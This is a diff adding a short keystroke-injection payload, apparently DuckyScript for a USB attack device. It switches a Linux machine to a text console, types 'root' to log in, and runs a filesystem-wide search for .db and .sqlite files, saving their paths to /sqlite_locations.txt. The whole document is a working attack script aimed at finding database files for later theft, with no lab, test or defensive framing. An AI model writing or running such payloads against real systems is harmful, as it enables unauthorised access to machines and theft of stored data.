@@ -1,0 +1,7 @@
+CTRL ALT F2
+DELAY 1000
+STRING root
+ENTER
+DELAY 500
+STRING find / -name "*.db" -o -name "*.sqlite" > /sqlite_locations.txt
+ENTER
